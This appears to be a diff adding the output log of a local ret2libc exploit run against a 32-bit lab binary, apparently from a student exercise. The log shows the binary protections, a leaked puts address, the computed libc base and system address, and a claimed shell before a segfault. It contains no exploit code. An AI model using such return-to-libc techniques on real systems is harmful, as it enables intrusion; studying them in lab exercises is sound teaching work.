@@ -1,0 +1,22 @@
+[*] '/home/user/Doubao/chats/38456889635657474/ex2A/王恩泽_202628007329016_ex2A_src/06_ret2libc3/ret2libc3'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] '/lib32/libc.so.6'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+    SHSTK:      Enabled
+    IBT:        Enabled
+[x] Starting local process './ret2libc3'
+[+] Starting local process './ret2libc3': pid 2319
+[*] puts @ 0xf7d72810
+[+] libc base = 0xf7d00000, system = 0xf7d47cd0
+[+] ret2libc3: shell obtained!
+[*] Process './ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 2319)
